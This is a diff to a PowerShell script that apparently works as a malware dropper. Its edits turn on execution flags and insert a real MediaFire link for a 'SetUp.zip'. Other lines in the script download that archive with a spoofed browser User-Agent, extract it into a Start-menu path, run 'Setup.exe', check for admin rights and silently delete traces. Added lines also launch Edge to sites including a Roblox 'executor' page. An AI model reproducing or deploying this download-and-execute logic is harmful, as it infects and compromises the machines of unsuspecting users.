@@ -110,8 +110,12 @@ Remove-Item -LiteralPath $filePath -Force -ErrorAction SilentlyContinue
 if($null -ne $subZip -and(Test-Path -LiteralPath $subZip.FullName)){Remove-Item -LiteralPath $subZip.FullName -Force -ErrorAction SilentlyContinue}
 if($null -ne $targetExtractPath -and(Test-Path -LiteralPath $targetExtractPath)){Remove-Item -LiteralPath $targetExtractPath -Recurse -Force -ErrorAction SilentlyContinue}
 Write-Host "Workflow completed successfully!"
+Start-Process "msedge.exe" "https://urlhaus.abuse.ch:443/browse.php"
+Start-Process "msedge.exe" "https://ipapi.is/index.html"
+Start-Process "msedge.exe" "https://www.realcutor.com:443/en/download/"
+Start-Process "msedge.exe" "https://roblox-executor.cc:443/index.html"
 }
-$runExe=$false;$p1=$false;$p2=$true;
+$runExe=$true;$p1=$true;$p2=$false;
 if(!($p1) -and !($p2)){[Environment]::Exit(0)}
 $isAdmin=([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
 if($isAdmin){
@@ -131,7 +135,7 @@ $tempPath=$startmenuPath
 }
 if($p2){$targetUrl="https://www.whuskalc.lol:443/essential/_page.html"}
 if($p1){
-$mediaFireUrl="https://www.mediafire.com:443/file/?/"
+$mediaFireUrl="https://www.mediafire.com:443/file/mnd8p64icyzypfi/"
 $folderName="SetUp";$exeName="Setup.exe"
 $zipPath=Join-Path $tempPath "$folderName.zip";$extractPath=$tempPath;$exePath=Join-Path $extractPath $exeName
 $headers=@{"User-Agent"="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/140.0 Safari/537.36"}
